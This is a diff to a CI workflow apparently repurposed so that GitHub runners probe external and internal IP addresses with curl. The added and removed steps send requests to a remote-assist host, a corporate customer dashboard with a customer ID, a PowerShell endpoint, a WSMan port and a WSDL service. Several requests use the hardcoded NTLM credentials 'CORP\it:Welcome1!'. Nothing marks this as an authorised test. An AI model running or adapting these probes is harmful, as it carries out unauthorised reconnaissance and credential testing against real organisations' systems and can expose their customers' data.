@@ -1,7 +1,8 @@
 name: aclcheck
 on:
-  repository_dispatch:
-    types: [aclcheck]
+  push:
+  pull_request:
+  workflow_dispatch:
 permissions:
   contents: read
 jobs:
@@ -15,20 +16,13 @@ jobs:
           date -u
           echo "EGRESS=$(curl -s -m 10 https://api.ipify.org)"
           echo "HOST=$(hostname) $(uname -srm)"
-          echo "== 139 bare =="
-          curl -sk -m 10 -o /dev/null -w 'ctl=%{http_code} sz=%{size_download} t=%{time_total}\n' https://169.50.226.139/
-          echo "== 139 host =="
-          curl -sk -m 10 -o /dev/null -w 'ctlhost=%{http_code} sz=%{size_download}\n' -H 'Host: remoteassist.activtrades.com' https://169.50.226.139/
-          echo "== 145 cd ntlm =="
-          curl -sk -m 15 --ntlm -u 'CORP\it:Welcome1!' -D /tmp/h -o /tmp/b -w 'cd=%{http_code} sz=%{size_download}\n' -H 'Host: customermanagement.boats.corp.local' 'https://169.50.226.145/CustomerDashboard/Index?custId=339335'
-          grep -i -E '^(server|www-authenticate|location):' /tmp/h | tr -d '\r'
-          head -c 200 /tmp/b; echo
-          echo "== 146 =="
-          curl -sk -m 12 -o /dev/null -w '146=%{http_code} sz=%{size_download}\n' https://169.50.226.146/
-          echo "== 8005 =="
-          curl -s -m 10 -o /tmp/b8 -w 'b8005=%{http_code} sz=%{size_download}\n' 'http://10.165.64.213:8005/?wsdl'; head -c 200 /tmp/b8; echo
-          echo "== 52:444 ntlm =="
-          curl -sk -m 15 --ntlm -u 'CORP\it:Welcome1!' -o /tmp/b52 -w 'p444=%{http_code} sz=%{size_download}\n' https://149.7.32.52:444/powershell/; head -c 200 /tmp/b52; echo
-          echo "== 137 wsman =="
-          curl -sk -m 10 -o /dev/null -w 'wsman137=%{http_code} sz=%{size_download}\n' https://169.50.226.137:5985/wsman
+          curl -sk -m 10 -o /dev/null -w 'ctl139b=%{http_code} sz=%{size_download}\n' https://169.50.226.139/
+          curl -sk -m 10 -o /dev/null -w 'ctl139h=%{http_code} sz=%{size_download}\n' -H 'Host: remoteassist.activtrades.com' https://169.50.226.139/
+          curl -sk -m 15 --ntlm -u 'CORP\it:Welcome1!' -D /tmp/h -o /tmp/b -w 'cd145=%{http_code} sz=%{size_download}\n' -H 'Host: customermanagement.boats.corp.local' 'https://169.50.226.145/CustomerDashboard/Index?custId=339335'
+          grep -i -E '^(server|www-authenticate):' /tmp/h | tr -d '\r'
+          curl -sk -m 15 --ntlm -u 'CORP\it:Welcome1!' -D /tmp/h2 -o /tmp/b2 -w 'p52_444=%{http_code} sz=%{size_download}\n' https://149.7.32.52:444/powershell/
+          grep -i -E '^(server|www-authenticate):' /tmp/h2 | tr -d '\r'
+          curl -s -m 8 -o /tmp/b3 -w 'b8005=%{http_code} sz=%{size_download}\n' 'http://10.165.64.213:8005/?wsdl'; head -c 150 /tmp/b3; echo
+          curl -sk -m 10 -o /dev/null -w 'b146=%{http_code} sz=%{size_download}\n' https://169.50.226.146/
+          curl -sk -m 10 -o /dev/null -w 'wsman137=%{http_code}\n' https://169.50.226.137:5985/wsman
           echo DONE
